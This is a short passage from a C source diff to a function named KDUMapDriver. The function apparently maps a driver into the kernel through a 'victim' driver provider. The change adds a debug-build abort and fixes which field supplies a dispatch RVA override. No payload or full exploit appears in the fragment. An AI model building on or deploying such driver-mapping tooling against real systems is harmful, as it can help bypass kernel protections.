+        "[!] Debug build, driver mapping is unavailable, abort\r\n");
+
+    return FALSE;
+#endif
+
     victimProv = Context->Victim;
 
     do {
@@ -1270,7 +1774,7 @@ BOOL KDUMapDriver(
             // Currently unused.
             //
             if (Context->DispatchRva != 0) {
-                ULONG overrideRva = (ULONG)Context->ArbitraryData;
+                ULONG overrideRva = (ULONG)Context->DispatchRva;
                 printf_s("[+] Victim dispatch RVA override: 0x%lX (signature said 0x%lX)\r\n",
                     overrideRva, dispatchOffset);
                 dispatchOffset = overrideRva;
